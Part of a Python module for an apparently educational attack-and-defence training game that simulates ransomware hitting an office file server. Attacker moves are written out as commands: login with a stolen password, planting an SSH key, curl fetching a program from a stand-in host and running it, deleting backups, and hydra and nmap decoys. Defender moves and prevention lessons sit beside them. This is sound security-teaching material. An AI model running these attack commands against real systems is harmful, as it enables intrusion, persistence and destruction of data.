@@ -1,0 +1,935 @@
+"""Ransomware: a stolen login, shared files anyone can change, backups within reach.
+
+Nothing here encrypts anything. "locker" is an invented program name, and the files are numbers.
+"""
+
+from __future__ import annotations
+
+import random
+from dataclasses import dataclass, field
+
+from ..engine.scenario import Command, Move, Result, Scenario, Stage, Technique, Vulnerability
+from ..engine.world import Side
+from .common import OFFICE, NetWorld, block_address, change_address, decoy, pick_addresses, show_log
+
+TARGET = "198.51.100.50"
+USER = "nina"
+PASSWORD = "Harbour-Kite-52"
+KEY_LABEL = "sync@laptop"
+FAKE_KEY = f"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAISIMULATED {KEY_LABEL}"
+ADMIN = "admin@files01:~$"
+INSIDE = f"{USER}@files01:~$"
+
+VALID_ACCOUNT = Technique("T1078", "Valid Accounts", "Initial Access")
+DISCOVERY = Technique("T1083", "File and Directory Discovery", "Discovery")
+SSH_KEYS = Technique("T1098.004", "SSH Authorized Keys", "Persistence")
+TOOL = Technique("T1105", "Ingress Tool Transfer", "Command and Control")
+NO_RECOVERY = Technique("T1490", "Inhibit System Recovery", "Impact")
+ENCRYPT = Technique("T1486", "Data Encrypted for Impact", "Impact")
+
+
+@dataclass
+class OfficeWorld(NetWorld):
+    # The file server. `encrypted` counts halves of the shared files.
+    second_factor: bool = False
+    locked: bool = False
+    isolated: bool = False
+    shares_open: bool = True
+    own_keys_allowed: bool = True
+    programs_anywhere: bool = True
+    backups_protected: bool = False
+    backups_exist: bool = True
+    separate_copy: bool = False
+    encrypted: int = 0
+    # A fast program gets through every file before anyone can step in.
+    fast_tool: bool = False
+    session: str | None = None
+    key_planted: bool = False
+    tool_present: bool = False
+    # What the attacker has learned
+    been_inside: bool = False
+    password_refused: bool = False
+    shares_found: bool = False
+    shares_refused: bool = False
+    has_key: bool = False
+    key_refused: bool = False
+    programs_refused: bool = False
+    backups_refused: bool = False
+    backups_deleted: bool = False
+    # What the defender has found and not dealt with yet
+    found: set[str] = field(default_factory=set)
+
+    @property
+    def usable_backup(self) -> bool:
+        return self.separate_copy or self.backups_exist
+
+    @property
+    def asset_lost(self) -> bool:
+        return self.encrypted == 2 and not self.usable_backup
+
+    @property
+    def damage_left(self) -> bool:
+        return self.encrypted > 0
+
+    def reachable(self, address: str) -> bool:
+        return not self.isolated and super().reachable(address)
+
+
+def _password_works(w: OfficeWorld) -> bool:
+    return not (w.second_factor or w.locked)
+
+
+def _key_works(w: OfficeWorld) -> bool:
+    return w.key_planted and w.own_keys_allowed
+
+
+def attacker_has_way_in(w: OfficeWorld) -> bool:
+    if w.session:
+        return True
+    return w.some_address_gets_in() and (_password_works(w) or _key_works(w))
+
+
+# Attacker
+
+
+def _blocked(w: OfficeWorld, command: str) -> Result | None:
+    return w.connect(command, f"ssh: connect to host {TARGET} port 22: Connection timed out")
+
+
+def _sign_in(w: OfficeWorld, rng: random.Random) -> Result:
+    text = f"ssh {USER}@{TARGET}"
+    if failed := _blocked(w, text):
+        return failed
+    source = f"for {USER} port {rng.randrange(40000, 60000)} ssh2"
+    if not _password_works(w):
+        w.password_refused = True
+        w.write_log("ssh", "login", f"Failed password {source}")
+        out = f"{USER}@{TARGET}'s password:\n" + ("Verification code:" if w.second_factor else "Permission denied, please try again.")
+        why = "The server now asks for a code from a phone as well." if w.second_factor else "The account has been locked."
+        return Result(False, [Command(text, out)], why)
+    w.write_log("ssh", "login", f"Accepted password {source}")
+    w.session, w.been_inside = w.address, True
+    out = f"{USER}@{TARGET}'s password:\nWelcome to files01\n{INSIDE}"
+    return Result(True, [Command(text, out)], f"The attacker is logged in as {USER}, with a password bought from someone else.")
+
+
+def _use_key(w: OfficeWorld, rng: random.Random) -> Result:
+    text = f"ssh -i spare_key {USER}@{TARGET}"
+    if failed := _blocked(w, text):
+        return failed
+    if not _key_works(w):
+        w.key_refused = True
+        return Result(False, [Command(text, f"{USER}@{TARGET}: Permission denied (publickey).")], "The spare key no longer works.")
+    w.write_log("ssh", "login", f"Accepted publickey for {USER} port {rng.randrange(40000, 60000)} ssh2")
+    w.session = w.address
+    return Result(True, [Command(text, f"Welcome to files01\n{INSIDE}")], "The spare key let the attacker back in, without a password.")
+
+
+def _look(w: OfficeWorld, rng: random.Random) -> Result:
+    text = "find /srv/shares -maxdepth 1 -writable"
+    w.shares_found = True
+    if not w.shares_open:
+        w.shares_refused = True
+        return Result(False, [Command(text, f"/srv/shares/{USER}", INSIDE)], f"{USER} can change only their own folder.")
+    out = "/srv/shares/accounts\n/srv/shares/contracts\n/srv/shares/projects\n/srv/shares/nina"
+    return Result(True, [Command(text, out, INSIDE)], f"{USER} can change every shared folder, so the attacker can too.")
+
+
+def _add_key(w: OfficeWorld, rng: random.Random) -> Result:
+    w.key_planted = w.has_key = True
+    w.key_refused = False
+    text = f'echo "{FAKE_KEY}" >> ~/.ssh/authorized_keys'
+    return Result(True, [Command(text, "", INSIDE)], "The attacker's own key is now listed for this account.")
+
+
+def _bring_tool(w: OfficeWorld, rng: random.Random) -> Result:
+    text = "curl -s -o /tmp/locker http://192.0.2.10/locker && /tmp/locker --version"
+    if not w.programs_anywhere:
+        w.programs_refused = True
+        out = "bash: /tmp/locker: Permission denied"
+        return Result(False, [Command(text, out, INSIDE)], "The server no longer runs programs from the temporary folder.")
+    w.tool_present = True
+    return Result(True, [Command(text, "locker 3.1 (simulated)", INSIDE)], "The ransomware is on the server and able to run.")
+
+
+def _delete_backups(w: OfficeWorld, rng: random.Random) -> Result:
+    text = "rm -r /srv/backups/nightly"
+    if w.backups_protected:
+        w.backups_refused = True
+        out = "rm: cannot remove '/srv/backups/nightly': Operation not permitted"
+        return Result(False, [Command(text, out, INSIDE)], "The backups are protected and cannot be deleted.")
+    w.backups_exist = False
+    w.backups_deleted = True
+    return Result(True, [Command(text, "", INSIDE)], "The nightly backups are gone. The files themselves are now the only copy here.")
+
+
+def _encrypt(w: OfficeWorld, rng: random.Random) -> Result:
+    text = "/tmp/locker --path /srv/shares"
+    if not w.tool_present:
+        return Result(False, [Command(text, "bash: /tmp/locker: No such file or directory", INSIDE)], "The ransomware has been removed.")
+    if not w.programs_anywhere:
+        w.programs_refused = True
+        out = "bash: /tmp/locker: Permission denied"
+        return Result(False, [Command(text, out, INSIDE)], "The server no longer runs programs from the temporary folder.")
+    if not w.shares_open:
+        w.shares_refused = True
+        out = "locker: 0 files changed, 18204 permission denied"
+        return Result(False, [Command(text, out, INSIDE)], f"{USER} may no longer change the shared folders, so nothing was encrypted.")
+    w.encrypted = 2 if w.fast_tool else w.encrypted + 1
+    # People notice at once when their documents stop opening.
+    w.seen.add("encrypt")
+    if w.encrypted == 1:
+        return Result(True, [Command(text, "locker: 9102 of 18204 files", INSIDE)], "Half of the shared files can no longer be opened.")
+    summary = "Every shared file is encrypted."
+    summary += " A backup could still bring them back." if w.usable_backup else " No backup is left to bring them back."
+    return Result(True, [Command(text, "locker: 18204 of 18204 files", INSIDE)], summary)
+
+
+def _inside(w: OfficeWorld) -> bool:
+    return w.session is not None
+
+
+def _has_reason(w: OfficeWorld) -> bool:
+    can_return = not w.password_refused or (w.has_key and not w.key_refused)
+    return can_return and not (w.shares_refused or w.programs_refused)
+
+
+ATTACKER_MOVES = (
+    Move(
+        id="sign_in",
+        typed=(f"ssh {USER}@{TARGET}", f"ssh -l {USER} {TARGET}"),
+        side="attacker",
+        title="Log in with the stolen password",
+        seconds=6,
+        stage="login",
+        technique=VALID_ACCOUNT,
+        vulnerabilities=("no_second_factor",),
+        available=lambda w: w.can_connect() and not _inside(w) and not w.password_refused,
+        run=_sign_in,
+        weight=lambda w: 9,
+        why=f"I bought {USER}'s password. If nothing else is asked, I am in.",
+        next_step="See which files I can change.",
+        lesson=(
+            "Many ransomware attacks start with a password that was stolen earlier, often through a fake email. "
+            "To the server it looks like a normal login."
+        ),
+        prevention="Ask for a second factor, such as a code from a phone. A stolen password is then not enough.",
+    ),
+    Move(
+        id="use_key",
+        typed=(f"ssh -i {USER}@{TARGET}",),
+        side="attacker",
+        title="Return with the spare key",
+        seconds=6,
+        technique=SSH_KEYS,
+        available=lambda w: w.can_connect() and not _inside(w) and w.has_key and not w.key_refused,
+        run=_use_key,
+        weight=lambda w: 8,
+        why="They closed my session, but my own key may still be listed.",
+        next_step="Carry on before they find the key.",
+        lesson="Locking the password does not affect a key. The account still opens for anyone whose key is listed.",
+        prevention="When you lock an account, remove its keys as well.",
+    ),
+    Move(
+        id="look_around",
+        typed=("find */srv/shares*", "ls */srv/shares*"),
+        side="attacker",
+        title="Find files to encrypt",
+        seconds=5,
+        stage="look",
+        technique=DISCOVERY,
+        vulnerabilities=("open_shares",),
+        available=lambda w: _inside(w) and not w.shares_found,
+        run=_look,
+        weight=lambda w: 9,
+        why="I want to know how much damage this one account can do.",
+        next_step="Make sure I can come back, then bring in my program.",
+        lesson="Ransomware can change only what its account can change. Here an ordinary user can change everyone's files.",
+        prevention="Let people change only the folders they work in.",
+    ),
+    Move(
+        id="add_key",
+        typed=("echo|printf|cat|tee *.ssh/authorized_keys",),
+        side="attacker",
+        title="Leave a spare key",
+        seconds=5,
+        stage="stay",
+        technique=SSH_KEYS,
+        vulnerabilities=("own_keys",),
+        available=lambda w: _inside(w) and (not w.has_key or w.key_refused) and w.own_keys_allowed,
+        run=_add_key,
+        weight=lambda w: 5,
+        why="If they change the password, my own key will still open the account.",
+        next_step="Bring in the ransomware.",
+        lesson="Each user can list keys that open their account. An attacker who is logged in can quietly add one.",
+        prevention="Keep the list of keys where only administrators can change it.",
+    ),
+    Move(
+        id="bring_tool",
+        typed=("curl|wget|scp */tmp/*", "curl|wget *locker*"),
+        side="attacker",
+        title="Bring in the ransomware",
+        seconds=8,
+        stage="tool",
+        technique=TOOL,
+        vulnerabilities=("programs_anywhere",),
+        available=lambda w: _inside(w) and w.shares_found and not (w.tool_present or w.programs_refused or w.shares_refused),
+        run=_bring_tool,
+        weight=lambda w: 7,
+        why="I have access to the files. Now I need the program that locks them.",
+        next_step="Delete the backups first, so nobody can undo it.",
+        lesson="The attacker downloads their own program into the temporary folder, where every user can write and run files.",
+        prevention="Do not allow programs to run from temporary folders.",
+    ),
+    Move(
+        id="delete_backups",
+        typed=("rm|shred|find */srv/backups*",),
+        side="attacker",
+        title="Delete the backups",
+        seconds=6,
+        stage="backups",
+        technique=NO_RECOVERY,
+        vulnerabilities=("reachable_backups",),
+        available=lambda w: _inside(w) and w.shares_found and not (w.backups_deleted or w.backups_refused),
+        run=_delete_backups,
+        weight=lambda w: 7 if w.tool_present else 5,
+        why="With a backup they could simply restore the files. I have to remove it first.",
+        next_step="Encrypt the shared files.",
+        lesson="Backups on the same server, open to the same account, disappear together with everything else.",
+        prevention="Protect backups so that no ordinary account can change them.",
+    ),
+    Move(
+        id="encrypt_files",
+        typed=("locker",),
+        side="attacker",
+        title="Encrypt the shared files",
+        seconds=20,
+        stage="encrypt",
+        technique=ENCRYPT,
+        vulnerabilities=("no_separate_copy",),
+        available=lambda w: (
+            _inside(w) and w.shares_found and w.tool_present and w.encrypted < 2 and not (w.shares_refused or w.programs_refused)
+        ),
+        run=_encrypt,
+        weight=lambda w: 9 if w.backups_deleted or w.backups_refused or w.encrypted else 1,
+        why="Everything is ready. Each minute I wait is a minute for them to notice me.",
+        next_step="Finish before anyone pulls the plug.",
+        lesson="The program scrambles each file with a key that only the attacker has, then demands money for it.",
+        prevention="Keep a separate copy somewhere this server cannot reach, and practice restoring it.",
+    ),
+    change_address(_has_reason),
+)
+
+
+# Defender
+
+
+def _cmd(text: str, output: str = "") -> Command:
+    return Command(text, output, ADMIN)
+
+
+def _read_login_log(w: OfficeWorld, rng: random.Random) -> Result:
+    new = w.read_log("ssh")
+    if any(e.text.startswith("Accepted") for e in new):
+        summary = f"{USER} logged in from an address outside the office. {USER.capitalize()} says it was not them."
+    elif new:
+        summary = f"Someone outside the office tried to log in as {USER} and failed."
+    else:
+        summary = "Nothing new in the login log."
+    return Result(bool(new), [_cmd("sudo journalctl -u ssh -n 20", show_log(new))], summary)
+
+
+def _list_sessions(w: OfficeWorld, rng: random.Random) -> Result:
+    rows = ["admin    pts/0   (203.0.113.8)"]
+    if w.session:
+        rows.append(f"{USER:<8} pts/1   ({w.session})")
+        w.seen.add("login")
+        w.hostile.add(w.session)
+    summary = f"{USER} is logged in from outside the office." if w.session else "Only the administrator is logged in."
+    return Result(bool(w.session), [_cmd("who", "\n".join(rows))], summary)
+
+
+def _check_changes(w: OfficeWorld, rng: random.Random) -> Result:
+    rows = []
+    if w.tool_present:
+        rows.append("/tmp/locker")
+        w.seen.add("tool")
+        w.found.add("tool")
+    if w.encrypted:
+        rows += ["/srv/shares/accounts/2026-budget.xlsx.locked", "/srv/shares/contracts/lease.pdf.locked"]
+        rows.append(f"... and {9102 * w.encrypted - 2} more")
+    if w.encrypted:
+        summary = "Thousands of files were renamed to .locked within minutes. This is ransomware."
+    elif rows:
+        summary = "An unknown program was just placed in the temporary folder."
+    else:
+        summary = "Only the usual changes to documents."
+    text = "sudo find /tmp /srv/shares -newermt '-1 hour' -type f"
+    return Result(bool(rows), [_cmd(text, "\n".join(rows))], summary)
+
+
+def _check_backups(w: OfficeWorld, rng: random.Random) -> Result:
+    if not w.backups_exist:
+        w.seen.add("backups")
+    out = "nightly  (last night, 212 GB)" if w.backups_exist else "total 0"
+    summary = (
+        "Last night's backup is there, but any user can delete it."
+        if w.backups_exist and not w.backups_protected
+        else "Last night's backup is there and protected."
+        if w.backups_exist
+        else "The backups have been deleted."
+    )
+    return Result(not w.backups_exist, [_cmd("sudo ls -l /srv/backups", out)], summary)
+
+
+def _check_keys(w: OfficeWorld, rng: random.Random) -> Result:
+    if w.key_planted:
+        w.seen.add("stay")
+        w.found.add("key")
+    summary = f"{USER.capitalize()} does not recognize this key." if w.key_planted else f"No unknown keys can open {USER}'s account."
+    text = f"sudo cat /home/{USER}/.ssh/authorized_keys"
+    return Result(w.key_planted, [_cmd(text, FAKE_KEY if w.key_planted else "")], summary)
+
+
+def _lock_account(w: OfficeWorld, rng: random.Random) -> Result:
+    closed = w.session is not None
+    w.locked, w.session = True, None
+    summary = f"{USER}'s password no longer works." + (" The attacker's session was closed." if closed else "")
+    return Result(
+        True,
+        [_cmd(f"sudo passwd -l {USER}", "passwd: password changed."), _cmd(f"sudo loginctl terminate-user {USER}")],
+        summary,
+    )
+
+
+def _isolate(w: OfficeWorld, rng: random.Random) -> Result:
+    w.isolated, w.session = True, None
+    return Result(
+        True,
+        [_cmd("sudo nmcli networking off")],
+        "The server is cut off from every network. The attacker is out, and so is the whole office until this is fixed.",
+    )
+
+
+def _second_factor(w: OfficeWorld, rng: random.Random) -> Result:
+    w.second_factor = True
+    rule = "AuthenticationMethods publickey keyboard-interactive:pam"
+    return Result(
+        True,
+        [
+            _cmd(f'echo "{rule}" | sudo tee /etc/ssh/sshd_config.d/00-second-factor.conf', rule),
+            _cmd("sudo systemctl reload ssh"),
+        ],
+        "A password login now also needs a code from a phone. Open sessions stay open.",
+    )
+
+
+def _restrict_shares(w: OfficeWorld, rng: random.Random) -> Result:
+    w.shares_open = False
+    return Result(
+        True,
+        [_cmd("sudo chmod -R o-w /srv/shares")],
+        "People can now change only their own team's folders.",
+    )
+
+
+def _remove_tool(w: OfficeWorld, rng: random.Random) -> Result:
+    w.tool_present = False
+    w.found.discard("tool")
+    return Result(
+        True,
+        [_cmd("sudo rm /tmp/locker"), _cmd("sudo pkill locker")],
+        "The program is gone. Someone who is still logged in could bring it back.",
+    )
+
+
+def _block_programs(w: OfficeWorld, rng: random.Random) -> Result:
+    w.programs_anywhere = False
+    return Result(
+        True,
+        [_cmd("sudo mount -o remount,noexec /tmp")],
+        "Nothing in the temporary folder can run any more, including the attacker's program.",
+    )
+
+
+def _protect_backups(w: OfficeWorld, rng: random.Random) -> Result:
+    w.backups_protected = True
+    if not w.backups_exist:
+        w.seen.add("backups")
+    summary = (
+        "Nobody can change or delete the backups until this protection is removed."
+        if w.backups_exist
+        else "New backups will be protected. The old ones are already gone."
+    )
+    return Result(True, [_cmd("sudo chattr -R +i /srv/backups")], summary)
+
+
+def _separate_copy(w: OfficeWorld, rng: random.Random) -> Result:
+    text = "sudo rsync -a /srv/backups/ backup@203.0.113.9:/vault/"
+    if not w.backups_exist:
+        w.seen.add("backups")
+        if w.encrypted:
+            return Result(False, [_cmd(text, "sent 0 files")], "The backups are already gone, so there is nothing left to copy.")
+        text = "sudo rsync -a /srv/shares/ backup@203.0.113.9:/vault/"
+    w.separate_copy = True
+    return Result(True, [_cmd(text, "sent 212 GB")], "A full copy is now on another machine, which this server cannot change.")
+
+
+def _remove_key(w: OfficeWorld, rng: random.Random) -> Result:
+    w.key_planted = False
+    w.found.discard("key")
+    text = f"sudo sed -i '/{KEY_LABEL}/d' /home/{USER}/.ssh/authorized_keys"
+    return Result(True, [_cmd(text)], "The attacker's key no longer opens the account. Open sessions stay open.")
+
+
+def _manage_keys(w: OfficeWorld, rng: random.Random) -> Result:
+    w.own_keys_allowed = False
+    rule = "AuthorizedKeysFile /etc/ssh/keys/%u"
+    return Result(
+        True,
+        [
+            _cmd(f'echo "{rule}" | sudo tee /etc/ssh/sshd_config.d/00-keys.conf', rule),
+            _cmd("sudo systemctl reload ssh"),
+        ],
+        "Only keys approved by an administrator work now, so keys that users or attackers added are ignored.",
+    )
+
+
+def _restore(w: OfficeWorld, rng: random.Random) -> Result:
+    source = "/srv/backups/nightly/" if w.backups_exist else "backup@203.0.113.9:/vault/nightly/"
+    text = f"sudo rsync -a {source} /srv/shares/"
+    if not w.usable_backup:
+        w.seen.add("backups")
+        out = 'rsync: change_dir "/srv/backups/nightly" failed: No such file or directory'
+        return Result(False, [_cmd("sudo rsync -a /srv/backups/nightly/ /srv/shares/", out)], "There is no backup left to restore from.")
+    w.encrypted = 0
+    return Result(True, [_cmd(text, "18204 files restored")], "The shared files are back, as they were last night.")
+
+
+DEFENDER_MOVES = (
+    Move(
+        id="read_login_log",
+        typed=("journalctl -u ssh|sshd|ssh.service", "journalctl -ussh|-usshd", "cat|less|more|tail|head|grep *auth.log", "last"),
+        side="defender",
+        title="Read the login log",
+        seconds=10,
+        available=lambda w: True,
+        run=_read_login_log,
+        weight=lambda w: 5 if not w.hostile else 2,
+        why="The login log shows who came in, and from where.",
+        next_step="Check anything from outside the office.",
+        lesson="A correct password from an unusual place is the main clue here. There are no failed attempts to give the attacker away.",
+        prevention="Set up an alert for logins from new addresses.",
+    ),
+    Move(
+        id="list_sessions",
+        typed=("who", "w", "loginctl list-sessions", "loginctl"),
+        side="defender",
+        title="See who is logged in",
+        seconds=5,
+        available=lambda w: True,
+        run=_list_sessions,
+        weight=lambda w: 4,
+        why="If someone is inside right now, I want to see it.",
+        next_step="Close any session that does not belong.",
+        lesson="who lists every open session, with the address each one came from.",
+        prevention="Close sessions that have been idle for a while.",
+    ),
+    Move(
+        id="check_changes",
+        typed=("find */srv/shares*|/tmp*", "ls */tmp*", "ls */srv/shares*"),
+        side="defender",
+        title="Look for unusual file changes",
+        seconds=8,
+        available=lambda w: True,
+        run=_check_changes,
+        weight=lambda w: 4,
+        why="Ransomware changes thousands of files. The traces show up here first.",
+        next_step="Stop whatever is making the changes.",
+        lesson="New programs in a temporary folder, or many files renamed at once, are early signs of ransomware.",
+        prevention="Raise an alert when one account changes hundreds of files in a minute.",
+    ),
+    Move(
+        id="check_backups",
+        typed=("ls */srv/backups*", "find|du|stat */srv/backups*"),
+        side="defender",
+        title="Check the backups",
+        seconds=5,
+        available=lambda w: True,
+        run=_check_backups,
+        weight=lambda w: 2 if w.attack_seen else 1,
+        why="Backups decide how bad this can get. I need to know they are there.",
+        next_step="Protect them, and copy them somewhere else.",
+        lesson="Attackers go for the backups first, because a victim who can restore has no reason to pay.",
+        prevention="Test a restore every month. A backup nobody has tried may not work.",
+    ),
+    Move(
+        id="check_keys",
+        typed=(f"cat|less|more|tail|head|grep|ls *{USER}/.ssh*",),
+        side="defender",
+        title="Look for added keys",
+        seconds=5,
+        available=lambda w: "login" in w.seen,
+        run=_check_keys,
+        weight=lambda w: 0.5 if "key" in w.found else 4,
+        why="An intruder often leaves a key so they can come back without the password.",
+        next_step="Remove any key nobody recognizes.",
+        lesson="Every key in this file opens the account. An unknown one is a way back in that survives a new password.",
+        prevention="Keep a list of approved keys and compare against it automatically.",
+    ),
+    block_address(ADMIN, "An open session stays open."),
+    Move(
+        id="lock_account",
+        typed=(f"passwd -l|--lock {USER}", f"usermod -L|--lock {USER}", f"loginctl terminate-user {USER}", f"pkill|killall -u {USER}"),
+        side="defender",
+        title="Lock the account and close its sessions",
+        seconds=8,
+        available=lambda w: "login" in w.seen and not w.locked,
+        run=_lock_account,
+        weight=lambda w: 4,
+        why=f"{USER.capitalize()}'s account is in the wrong hands. This throws them out.",
+        next_step="Look for a key they may have left.",
+        lesson="Locking stops the password, and closing the session throws the attacker out. A key they added still works.",
+        prevention="Have a written plan, so anyone on the team can do this within minutes.",
+    ),
+    Move(
+        id="isolate_server",
+        typed=("nmcli networking off", "ip link down", "ifconfig down", "ufw default deny"),
+        side="defender",
+        title="Cut the server off from the network",
+        seconds=3,
+        available=lambda w: w.attack_seen and not w.isolated,
+        run=_isolate,
+        weight=lambda w: 2 if "encrypt" in w.seen or "tool" in w.seen else 0.6,
+        why="Every minute online costs more files. Unplugging it stops everything at once.",
+        next_step="Fix the weaknesses before reconnecting it.",
+        lesson=(
+            "Isolation is the first step in most ransomware plans. It ends every session immediately, "
+            "but it also stops the office from working, and it fixes no weakness."
+        ),
+        prevention="Decide in advance who may take a server offline, so nobody has to ask during an attack.",
+    ),
+    Move(
+        id="second_factor",
+        typed=("echo|printf|tee|sed ~*authenticationmethods* *ssh*",),
+        side="defender",
+        title="Ask for a second factor",
+        seconds=15,
+        vulnerabilities=("no_second_factor",),
+        available=lambda w: "login" in w.seen and not w.second_factor,
+        run=_second_factor,
+        weight=lambda w: 2.5,
+        why="A stolen password should not be enough to get in.",
+        next_step="Close any session that is already open.",
+        lesson="The attacker has the password but not the phone. People who are already logged in stay logged in.",
+        prevention="Turn this on for every account that can log in from outside.",
+    ),
+    Move(
+        id="restrict_shares",
+        typed=("chmod *w* */srv/shares*", "setfacl */srv/shares*", "chown|chgrp */srv/shares*"),
+        side="defender",
+        title="Limit who can change shared files",
+        seconds=10,
+        vulnerabilities=("open_shares",),
+        available=lambda w: w.attack_seen and w.shares_open,
+        run=_restrict_shares,
+        weight=lambda w: 2,
+        why="One stolen account should not be able to damage everyone's work.",
+        next_step="Get the attacker out.",
+        lesson="Ransomware runs with the rights of the account it uses. With fewer rights, it can damage fewer files.",
+        prevention="Review who can change each folder at least once a year.",
+    ),
+    Move(
+        id="remove_tool",
+        typed=("rm|mv|shred|unlink */tmp/locker*", "pkill|killall *locker*"),
+        side="defender",
+        title="Delete the attacker's program",
+        seconds=4,
+        available=lambda w: "tool" in w.found,
+        run=_remove_tool,
+        weight=lambda w: 5,
+        why="Without this program they cannot encrypt anything.",
+        next_step="Make sure it cannot come back.",
+        lesson="This stops the encryption for now. An attacker who is still logged in needs one command to download it again.",
+        prevention="Use malware protection that removes known ransomware by itself.",
+    ),
+    Move(
+        id="block_programs",
+        typed=("mount *noexec* /tmp",),
+        side="defender",
+        title="Block programs in the temporary folder",
+        seconds=6,
+        vulnerabilities=("programs_anywhere",),
+        available=lambda w: bool(w.seen & {"tool", "encrypt"}) and w.programs_anywhere,
+        run=_block_programs,
+        weight=lambda w: 3,
+        why="Nothing useful ever runs from the temporary folder.",
+        next_step="Get the attacker out.",
+        lesson="Files can still be saved there, but none of them can be started. The attacker's program becomes useless.",
+        prevention="Allow only approved programs to run on servers.",
+    ),
+    Move(
+        id="protect_backups",
+        typed=("chattr *+i* */srv/backups*",),
+        side="defender",
+        title="Protect the backups",
+        seconds=5,
+        vulnerabilities=("reachable_backups",),
+        available=lambda w: w.attack_seen and not w.backups_protected,
+        run=_protect_backups,
+        weight=lambda w: 2.5,
+        why="If the backups survive, we can undo everything else.",
+        next_step="Copy them to another machine.",
+        lesson="This flag stops ordinary accounts, including the stolen one, from changing or deleting the backups.",
+        prevention="Use backup storage that refuses changes for a fixed number of days.",
+    ),
+    Move(
+        id="separate_copy",
+        typed=("rsync|scp */srv/backups* *@*:*", "rsync|scp */srv/shares* *@*:*"),
+        side="defender",
+        title="Copy the backups to another machine",
+        seconds=30,
+        vulnerabilities=("no_separate_copy",),
+        available=lambda w: (
+            w.attack_seen and not w.separate_copy and not ("backups" in w.seen and w.encrypted > 0)
+        ),
+        run=_separate_copy,
+        weight=lambda w: 1,
+        why="A copy they cannot reach takes away their whole threat.",
+        next_step="Get the attacker out.",
+        lesson="The attacker controls this server at most. A copy on another machine, with its own login, stays out of reach.",
+        prevention="Keep three copies, on two kinds of storage, with one somewhere else.",
+    ),
+    Move(
+        id="remove_key",
+        typed=(f"sed|rm *{USER}/.ssh/authorized_keys",),
+        side="defender",
+        title="Delete the added key",
+        seconds=5,
+        available=lambda w: "key" in w.found,
+        run=_remove_key,
+        weight=lambda w: 8,
+        why="With this key they can walk back in, whatever we do to the password.",
+        next_step="Stop users from adding keys themselves.",
+        lesson="Deleting the key closes the spare door. A session that is already open is not affected.",
+        prevention="Get an alert whenever a list of keys changes.",
+    ),
+    Move(
+        id="manage_keys",
+        typed=("echo|printf|tee|sed ~*authorizedkeysfile* *ssh*",),
+        side="defender",
+        title="Allow only approved keys",
+        seconds=10,
+        vulnerabilities=("own_keys",),
+        available=lambda w: "stay" in w.seen and w.own_keys_allowed,
+        run=_manage_keys,
+        weight=lambda w: 4,
+        why="If only administrators can add keys, an intruder cannot leave one.",
+        next_step="Bring back any damaged files.",
+        lesson="The server now reads keys from a folder that users cannot change, so the attacker's key is ignored.",
+        prevention="Use this setting on every server from the start.",
+    ),
+    Move(
+        id="restore_files",
+        # The longer pattern wins over the one for copying to the other machine.
+        typed=("rsync|cp|tar */srv/shares*", "rsync|scp /srv/shares* *@*:*nightly* *@*:*"),
+        side="defender",
+        title="Restore the files from the backup",
+        seconds=60,
+        available=lambda w: w.encrypted > 0 and not ("backups" in w.seen and not w.separate_copy),
+        run=_restore,
+        weight=lambda w: 6 if w.locked or w.isolated else 1.5,
+        why="The backup has everything as it was last night.",
+        next_step="Make sure this cannot happen again.",
+        lesson="A good backup makes the ransom pointless. Restore only once the attacker is out, or they can encrypt it all again.",
+        prevention="Practice a full restore, so you know how long it takes.",
+    ),
+)
+
+DECOYS = (
+    decoy(
+        id="send_ransom_note",
+        side="attacker",
+        title="Demand money right away",
+        command=f'mail -s "Your files" office@{TARGET} < note.txt',
+        output="mail: message sent",
+        summary="The office laughed it off, because every file still opens.",
+        lesson="A threat without damage gets no money, and it warns the defender that someone is there.",
+        typed=("mail|sendmail *",),
+        seconds=10,
+    ),
+    decoy(
+        id="scan_ports",
+        side="attacker",
+        title="Scan for other open services",
+        command=f"nmap -sV {TARGET}",
+        output="22/tcp open  ssh  OpenSSH 9.6p1 Ubuntu\nNot shown: 999 filtered ports",
+        summary="Only SSH answers.",
+        lesson="The attacker already has a working login, so looking for other ways in only costs time.",
+        typed=("nmap *",),
+        seconds=20,
+    ),
+    decoy(
+        id="guess_root",
+        side="attacker",
+        title="Guess the administrator's password",
+        command=f"hydra -l root -P wordlist.txt ssh://{TARGET}",
+        output="[STATUS] attack finished\n0 of 1 target completed, 0 valid password found",
+        summary="The server does not let root in with a password.",
+        lesson="An ordinary account is enough here, because it can already change every shared file.",
+        typed=("hydra|medusa|ncrack *",),
+        seconds=45,
+    ),
+    decoy(
+        id="restart_server",
+        side="defender",
+        title="Restart the file sharing service",
+        command="sudo systemctl restart smbd",
+        output="",
+        summary="File sharing is back. Nothing about the attacker changed.",
+        lesson="The attacker is not using file sharing, so restarting it does not touch their session.",
+        typed=("systemctl|service restart *", "reboot"),
+        prompt=ADMIN,
+    ),
+    decoy(
+        id="warn_staff",
+        side="defender",
+        title="Send a warning to everyone",
+        command='echo "Please watch out for strange emails" | sudo wall',
+        output="Broadcast message from admin@files01",
+        summary="Staff have been warned. The attacker already has the password they need.",
+        lesson="Warnings help prevent the next stolen password. They do nothing about the one in use now.",
+        typed=("wall", "echo|printf wall", "mail *"),
+        prompt=ADMIN,
+    ),
+    decoy(
+        id="check_disk",
+        side="defender",
+        title="Check the disk space",
+        command="df -h /srv",
+        output="Filesystem  Size  Used Avail Use% Mounted on\n/dev/sdb1   1.8T  640G  1.1T  37% /srv",
+        summary="There is plenty of space.",
+        lesson="Encrypted files are about as large as the originals, so disk space gives nothing away.",
+        typed=("df",),
+        prompt=ADMIN,
+    ),
+)
+
+
+def situation(w: OfficeWorld, side: Side) -> list[str]:
+    if side == "defender":
+        halves = {1: "Half of the shared files do", 2: "None of the shared files"}
+        found = [
+            ("login" in w.seen, f"Someone outside the office is using {USER}'s account."),
+            (w.encrypted > 0, f"Staff report a problem: {halves.get(w.encrypted, '')} {'not ' if w.encrypted == 1 else ''}open any more."),
+            ("tool" in w.found, "The attacker's program is at /tmp/locker."),
+            ("key" in w.found, f"An unknown key opens {USER}'s account."),
+            ("backups" in w.seen, "The nightly backups were deleted."),
+            (w.locked, f"{USER}'s account is locked."),
+            (w.isolated, "The server is cut off from the network."),
+            (w.second_factor, "Password logins need a second factor."),
+            (not w.shares_open, "People can change only their own team's folders."),
+            (not w.programs_anywhere, "Programs in the temporary folder cannot run."),
+            (w.backups_protected, "The backup folder is protected."),
+            (w.separate_copy, "There is a copy of the files on another machine."),
+            (not w.own_keys_allowed, "Only approved keys work."),
+        ]
+        return w.defender_address_facts() + [text for yes, text in found if yes]
+    found = [
